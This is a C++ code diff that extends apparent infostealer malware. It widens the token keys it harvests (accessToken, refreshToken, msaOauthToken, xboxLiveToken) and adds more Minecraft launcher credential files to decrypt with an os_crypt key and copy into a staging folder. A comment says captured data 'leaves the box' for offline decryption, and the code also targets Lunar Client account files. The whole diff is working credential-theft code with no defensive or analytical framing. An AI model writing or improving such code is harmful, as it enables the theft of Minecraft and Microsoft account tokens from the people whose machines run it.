@@ -91,7 +91,8 @@ std::string sibling(const J& obj, std::initializer_list<const char*> keys) {
 // Names/uuids come from siblings or a nested minecraftProfile object.
 void scan_tree(const std::string& label, const J& j) {
     if (j.type == J::Obj) {
-        const char* token_keys[] = {"refreshToken", "accessToken", "sessionToken", "token", "access_token"};
+        const char* token_keys[] = {"refreshToken", "accessToken", "sessionToken", "token",
+                                    "access_token", "msaOauthToken", "xboxLiveToken"};
         for (const char* key : token_keys) {
             const J* tok = j.get(key);
             if (!tok || tok->type != J::Str || tok->s.size() < 8) continue;
@@ -605,9 +606,10 @@ std::vector<VanillaRoot> vanilla_roots() {
 // Whatever stays sealed still leaves the box verbatim — decryptable offline.
 void capture_vanilla_raw(const fs::path& stage, const std::string& label, const fs::path& dir) {
     std::error_code ec;
-    const char* files[] = {"launcher_accounts.json", "launcher_profiles.json",
-                           "launcher_profiles_microsoft_store.json",
-                           "launcher_msa_credentials.bin"};
+    const char* files[] = {"launcher_accounts.json", "launcher_accounts_microsoft_store.json",
+                           "launcher_profiles.json", "launcher_profiles_microsoft_store.json",
+                           "launcher_msa_credentials.bin", "launcher_msa_credentials.json",
+                           "launcher_entitlements.json", "launcher_product_state.json"};
     fs::path out = stage / "extra" / "minecraft" / "vanilla" / label;
     for (const char* name : files) {
         fs::path src = dir / name;
@@ -664,9 +666,11 @@ void collect_minecraft(const fs::path& stage) {
         logmsg("minecraft/" + root.label + ": " + root.dir.string() +
                (key.empty() ? " (no os_crypt key)" : " (os_crypt key)"));
         extract_vanilla(root.label, root.dir / "launcher_accounts.json", key);
+        extract_vanilla(root.label, root.dir / "launcher_accounts_microsoft_store.json", key);
         extract_vanilla(root.label, root.dir / "launcher_profiles_microsoft_store.json", key);
         extract_vanilla_legacy(root.label + "-legacy", root.dir / "launcher_profiles.json");
         extract_msa_blob(root.label + "-msa", root.dir / "launcher_msa_credentials.bin", key);
+        extract_msa_blob(root.label + "-msa-json", root.dir / "launcher_msa_credentials.json", key);
         capture_vanilla_raw(stage, root.label, root.dir);
     }
     extract_lunar("lunar", ROAM / ".lunarclient" / "settings" / "game" / "accounts.json");
